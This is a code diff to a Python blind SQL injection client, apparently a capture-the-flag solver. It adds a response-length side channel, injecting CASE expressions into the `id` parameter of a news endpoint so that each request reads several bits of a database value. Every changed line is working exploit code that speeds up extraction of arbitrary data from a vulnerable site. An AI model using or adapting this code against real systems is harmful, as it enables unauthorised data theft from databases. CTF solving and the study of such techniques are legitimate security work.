@@ -15,6 +15,10 @@ HERE = os.path.dirname(os.path.abspath(__file__))
 CHAL = os.path.join(HERE, 'chal.html')
 SOLVER = os.path.join(HERE, 'solve.js')
 
+# the length channel is a property of the site, not of a connection, so every
+# worker in the process shares one discovery
+_CHANNEL = None
+
 
 class Client:
     def __init__(self, timeout=25):
@@ -120,6 +124,86 @@ class Client:
     def truthy(self, cond):
         return len(self.news('1 AND (' + cond + ')')) > 100
 
+    # -- length channel ---------------------------------------------------
+    #
+    # The news handler renders one ks_news row and nothing else, so the size
+    # of the response is a function of which row was picked.  `id` is injected
+    # as a bare expression (`WHERE id = <value>`), so the row can be chosen
+    # with a CASE expression.  Every distinct rendered length is one symbol,
+    # which turns the oracle from 1 bit per request into log2(symbols) bits.
+    # A NULL id selects no row at all, which is the natural "value is zero"
+    # (end of string) signal.
+
+    EMPTY_LEN = 9          # response for "no row matched"
+
+    def discover_channel(self, probe=40):
+        """Find news rows whose rendered length differs, and remember them."""
+        global _CHANNEL
+        if _CHANNEL:
+            self.chan, self.chan_by_len, self.chan_ids = _CHANNEL
+            return self.chan
+        seen = {}
+        for nid in range(1, probe + 1):
+            try:
+                ln = self.news_len(str(nid))
+            except Exception:
+                continue
+            if ln <= 100:
+                continue
+            if ln not in seen:
+                seen[ln] = nid
+        # keep the symbols ordered by length so the mapping is deterministic
+        self.chan = [(nid, ln) for ln, nid in sorted(seen.items(), key=lambda kv: kv[1])]
+        self.chan_by_len = {ln: i for i, (nid, ln) in enumerate(self.chan)}
+        self.chan_ids = [nid for nid, _ in self.chan]
+        _CHANNEL = (self.chan, self.chan_by_len, self.chan_ids)
+        return self.chan
+
+    def news_len(self, idfield):
+        """Rendered size of the news response for a given raw `id` value."""
+        return len(self.post('/index.php', {'get_one_news': '1', 'id': idfield}))
+
+    def byte_value(self, expr, pos):
+        """Return the byte at `pos` of expr, or 0 when the string ended.
+
+        Uses the length channel: one request narrows the candidate byte range
+        down to one bucket per news row, so a byte costs ceil(log_k(256))
+        requests instead of the eight a boolean binary search needs.
+        """
+        if not hasattr(self, 'chan'):
+            self.discover_channel()
+        sub = 'ASCII(SUBSTRING((%s),%d,1))' % (expr, pos)
+        lo, hi = 1, 255
+        while True:
+            n = hi - lo + 1
+            k = len(self.chan)
+            if n <= k:
+                buckets = [(lo + i, lo + i) for i in range(n)]
+            else:
+                step = (n + k - 1) // k
+                buckets = []
+                for i in range(k):
+                    a = lo + i * step
+                    if a > hi:
+                        break
+                    buckets.append((a, min(hi, a + step - 1)))
+            conds = ['WHEN %s=0 THEN NULL' % sub]
+            for i, (a, b) in enumerate(buckets):
+                if i == len(buckets) - 1:
+                    conds.append('ELSE %d' % self.chan_ids[i])
+                else:
+                    conds.append('WHEN %s<%d THEN %d' % (sub, b + 1, self.chan_ids[i]))
+            ln = self.news_len('(CASE ' + ' '.join(conds) + ' END)')
+            idx = self.chan_by_len.get(ln)
+            if idx is None:
+                if ln <= 100:
+                    return 0            # NULL id -> string ended
+                raise RuntimeError('unknown response length %d' % ln)
+            a, b = buckets[idx]
+            if a == b:
+                return a
+            lo, hi = a, b
+
     def count(self, expr, hi_max=1 << 20):
         """Binary search the integer value of expr.
 
@@ -139,25 +223,20 @@ class Client:
         return self.count('LENGTH((%s))' % expr, hi_max)
 
     def extract_bytes(self, expr, maxlen=200, label='', progress_every=0):
-        """Extract the raw bytes of expr, one byte at a time, via the boolean oracle.
+        """Extract the raw bytes of expr, one byte at a time.
 
         The scan is terminator driven: ASCII(SUBSTRING(x, pos, 1)) is 0 once pos
-        runs past the end of the string, so the byte search runs over 0..255 and
-        stops on 0.  That avoids a separate length probe (and the off-by-one
-        that a length probe introduces).
+        runs past the end of the string, so the byte search stops on 0 and no
+        separate length probe is needed.  Bytes come off the length channel,
+        which spends four requests where a boolean binary search would spend
+        eight.
         """
         out = bytearray()
         for pos in range(1, maxlen + 1):
-            lo, hi = 0, 255
-            while lo < hi:
-                mid = (lo + hi) // 2
-                if self.truthy('ASCII(SUBSTRING((%s),%d,1))>%d' % (expr, pos, mid)):
-                    lo = mid + 1
-                else:
-                    hi = mid
-            if lo == 0:
+            b = self.byte_value(expr, pos)
+            if b == 0:
                 break
-            out.append(lo)
+            out.append(b)
             if progress_every and pos % progress_every == 0:
                 print('  [%s] %d/%d bytes' % (label, pos, maxlen), flush=True)
             if label and not progress_every:
